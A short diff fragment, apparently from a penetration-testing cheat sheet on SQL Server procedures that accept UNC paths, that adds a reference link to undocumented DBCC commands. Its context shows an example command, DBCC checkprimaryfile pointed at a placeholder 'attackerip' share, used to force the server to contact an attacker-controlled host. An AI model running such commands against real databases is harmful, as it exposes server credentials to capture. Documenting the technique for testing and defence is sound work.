@@ -72,6 +72,7 @@ Note: Almost every stored procedure/function listed below supports UNC file path
 <pre>
 DBCC checkprimaryfile ('\\attackerip\file')
 </pre>
+More Here: https://ss64.com/sql/dbcc_undocumented.html
 
 **CREATE ASSEMBLY**
 <pre>
